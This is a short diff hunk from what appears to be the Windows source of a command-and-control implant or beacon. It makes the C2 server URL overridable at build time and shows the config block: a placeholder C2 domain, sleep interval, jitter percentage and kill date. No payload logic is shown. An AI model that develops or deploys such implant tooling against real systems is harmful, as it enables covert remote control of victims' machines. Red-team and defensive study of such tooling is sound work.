@@ -31,7 +31,9 @@ static const DWORD g_dwServerPubKeyDerLen = 294;
 // =============================================
 // CONFIGURATION — Edit these before building
 // =============================================
+#ifndef C2_SERVER_URL
 #define C2_SERVER_URL   "https://YOUR_C2_DOMAIN"
+#endif
 #define C2_SLEEP_MS     10000
 #define C2_JITTER_PCT   20
 #define C2_KILL_DATE    ""
